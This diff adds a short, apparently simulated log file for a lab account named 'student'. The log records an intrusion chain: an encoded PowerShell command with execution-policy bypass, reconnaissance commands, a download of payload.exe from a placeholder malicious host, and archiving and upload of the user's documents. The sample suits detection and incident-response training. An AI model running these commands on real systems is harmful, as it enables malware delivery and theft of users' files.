@@ -1,0 +1,15 @@
+2025-02-01 09:55:12 User login: student
+
+2025-02-01 10:02:44 powershell.exe -NoProfile -ExecutionPolicy Bypass -EncodedCommand SQBFAFgA...
+
+2025-02-01 10:03:01 whoami
+
+2025-02-01 10:03:10 ipconfig
+
+2025-02-01 10:03:44 net user
+
+2025-02-01 10:04:02 powershell.exe -Command Invoke-WebRequest http://malicious-site.com/payload.exe
+
+2025-02-01 10:05:33 powershell.exe -Command Compress-Archive C:\Users\student\Documents\data.zip
+
+2025-02-01 10:06:21 powershell.exe -Command Invoke-WebRequest -Upload data.zip
